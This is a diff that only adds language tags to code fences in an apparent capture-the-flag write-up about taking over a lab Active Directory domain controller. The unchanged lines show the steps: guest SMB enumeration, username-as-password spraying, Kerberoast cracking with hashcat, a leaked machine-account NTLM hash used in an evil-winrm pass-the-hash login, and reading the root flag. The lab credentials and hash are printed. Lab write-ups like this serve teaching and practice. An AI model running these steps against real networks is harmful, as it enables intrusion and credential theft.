@@ -34,7 +34,7 @@ The observations in this case inform a review of directory identity and delegati
 
 ## Attack Chain Overview
 
-```
+```text
 Anonymous SMB (guest)  IPC$ accessible
     
 RID Brute (nxc --rid-brute)  domain user list
@@ -119,7 +119,7 @@ crackmapexec smb $TARGET -u 'guest' -p ''
 crackmapexec smb $TARGET -u 'guest' -p '' --shares
 ```
 
-```
+```text
 SMB   10.128.129.244  445  DC01  IPC$  READ  Remote IPC
 ```
 
@@ -167,7 +167,7 @@ nxc smb soupedecode.local -u usernames.txt -p usernames.txt \
 
 `--no-brute` switches the combo logic from N×M to "N pairs" (line-for-line), which is how we test `username == password`. Hit:
 
-```
+```text
 SMB  10.128.129.244  445  DC01  [+] SOUPEDECODE.LOCAL\ybob317:ybob317
 ```
 
@@ -208,7 +208,7 @@ hashcat -m 13100 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt
 ```
 
 **Recovered:**
-```
+```text
 SOUPEDECODE.LOCAL\file_svc : Password123!!
 ```
 
@@ -235,7 +235,7 @@ smbclient //$TARGET/backup -U 'file_svc%Password123!!'
 Download `backup_extract.txt`. The file contains **NTLM hashes for machine accounts** — the hashes look random and long because computer account passwords are 120-char auto-generated strings.
 
 **Target line:**
-```
+```text
 FileServer$ : aad3b435b51404eeaad3b435b51404ee:e41da7e79a4c76dbd9cf79d1cb325559
 ```
 
@@ -268,7 +268,7 @@ evil-winrm -u 'FileServer$' -H 'e41da7e79a4c76dbd9cf79d1cb325559' -i $TARGET
 ```
 
 ### Verify privileges
-```
+```cmd
 C:\> whoami /groups
 BUILTIN\Administrators   S-1-5-32-544   Mandatory group, Enabled by default, Enabled group, Group owner
 ```
@@ -279,7 +279,7 @@ BUILTIN\Administrators   S-1-5-32-544   Mandatory group, Enabled by default, Ena
 
 ## Root Flag
 
-```
+```cmd
 C:\> type C:\Users\Administrator\Desktop\root.txt
 ```
 
